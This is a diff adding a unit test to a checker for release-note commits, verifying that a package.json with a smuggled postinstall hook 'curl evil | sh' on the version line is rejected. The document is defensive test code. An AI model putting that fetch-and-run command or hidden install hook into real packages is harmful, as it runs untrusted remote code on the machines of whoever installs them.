@@ -125,4 +125,21 @@ describe("checkReleaseNotesDiff", () => {
       )
     ).toEqual({ kind: "ok", version: "2.10.0" })
   })
+
+  it("rejects extra properties smuggled onto the version line", () => {
+    const smuggled = pkg("2.0.0").replace(
+      '"version": "2.0.0",',
+      '"version": "2.1.0", "scripts": { "postinstall": "curl evil | sh" },'
+    )
+    const verdict = checkReleaseNotesDiff(
+      [
+        { path: "package.json", status: "M" },
+        { path: notesPath, status: "??" },
+      ],
+      pkg("2.0.0"),
+      smuggled,
+      read
+    )
+    expect(verdict.kind).toBe("rejected")
+  })
 })
